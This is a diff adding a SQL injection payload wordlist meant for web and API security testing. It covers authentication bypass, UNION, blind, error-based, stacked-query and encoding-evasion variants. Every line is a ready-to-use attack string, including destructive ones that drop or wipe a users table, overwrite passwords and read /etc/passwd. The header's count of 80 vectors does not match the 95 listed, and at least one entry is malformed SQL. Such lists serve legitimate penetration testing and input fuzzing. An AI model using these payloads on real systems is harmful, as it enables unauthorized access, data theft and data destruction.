@@ -1,0 +1,114 @@
+# SQL Injection Payloads for API Testing
+# Оптимизировано для тестирования веб-приложений (80 векторов)
+# Категории: Authentication, UNION, Time-based, Boolean, Error-based
+
+# === AUTHENTICATION BYPASS (15) ===
+' OR 1=1--
+' OR '1'='1'--
+' OR '1'='1
+' OR 1=1#
+admin' OR '1'='1'--
+admin' OR 1=1--
+' OR '' = '
+' OR 1=1--"
+' OR 1=1 OR ''='
+" OR 1=1--
+" OR "1"="1"--
+" OR "1"="1
+" OR 1=1#
+') OR ('1'='1
+')) OR (('1'='1
+
+# === UNION BASED (15) ===
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT 1,2,3--
+' UNION SELECT 1,2,3,4--
+' UNION SELECT 1,2,3,4,5--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL--
+' UNION SELECT @@version--
+' UNION SELECT user(),database()--
+" UNION SELECT NULL--
+") UNION SELECT NULL--
+') UNION SELECT NULL--
+')) UNION SELECT NULL--
+' UNION ALL SELECT 1,2,3--
+
+# === TIME-BASED BLIND (15) ===
+' OR SLEEP(5)--
+" OR SLEEP(5)--
+' OR SLEEP(5)#
+" OR SLEEP(5)#
+1' OR SLEEP(5)--
+1" OR SLEEP(5)--
+') OR SLEEP(5)--
+") OR SLEEP(5)--
+'; WAITFOR DELAY '0:0:5'--
+"; WAITFOR DELAY '0:0:5'--
+'); WAITFOR DELAY '0:0:5'--
+"); WAITFOR DELAY '0:0:5'--
+1; WAITFOR DELAY '0:0:5'--
+' OR BENCHMARK(10000000,MD5(1))--
+" OR BENCHMARK(10000000,MD5(1))--
+
+# === BOOLEAN-BASED BLIND (15) ===
+' AND 1=1--
+' AND 1=0--
+" AND 1=1--
+" AND 1=0--
+' AND '1'='1'--
+' AND '1'='0'--
+" AND "1"="1"--
+" AND "1"="0"--
+') AND ('1'='1'--
+') AND ('1'='0'--
+")) AND (("1"="1"--
+")) AND (("1"="0"--
+' AND 1=1#
+" AND 1=1#
+' OR 1=1 AND 1=1--
+
+# === ERROR-BASED (10) ===
+' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--
+' AND UPDATEXML(1,CONCAT(0x7e,VERSION()),1)--
+' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(VERSION(),FLOOR(RAND(0)*2))X FROM INFORMATION_SCHEMA.TABLES GROUP BY X)A)--
+" AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--
+' OR 1=1 GROUP BY CONCAT(VERSION(),FLOOR(RAND(0)*2))--
+' AND 1=(SELECT COUNT(*) FROM INFORMATION_SCHEMA.TABLES WHERE TABLE_NAME>1)--
+' AND (SELECT COUNT(*) FROM INFORMATION_SCHEMA.COLUMNS WHERE COLUMN_NAME>1)--
+' AND 1=(SELECT LOAD_FILE('/etc/passwd'))--
+' AND 1=(SELECT * FROM (SELECT COUNT(*),CONCAT((SELECT DATABASE()),FLOOR(RAND(0)*2))X FROM INFORMATION_SCHEMA.TABLES GROUP BY X)A)--
+' OR ORDER BY 1--
+
+# === STACKED QUERIES (10) ===
+'; DROP TABLE users--
+'; DROP TABLE IF EXISTS users--
+'; INSERT INTO users VALUES('hacker','password')--
+'; UPDATE users SET password='hacked'--
+'; DELETE FROM users--
+"; DROP TABLE users--
+"); DROP TABLE users--
+')); DROP TABLE users--
+')); SELECT * FROM users--
+'; SELECT * FROM users--
+
+# === COMMENT SYMBOLS (5) ===
+'--
+#
+/**/OR/**/1/**/=/**/1--
+' OR /*!50000SELECT*/ 1--
+';--
+
+# === SPECIAL CHARACTERS / ENCODING (10) ===
+%27%20OR%201=1--
+%22%20OR%201=1--
+\x27 OR 1=1--
+&#39; OR 1=1--
+&#x27; OR 1=1--
+%2527%2520OR%25201=1--
+' OR 1=1%00
+' OR 1=1%0A
+' OR 1=1%0D
+' OR 1=1%09
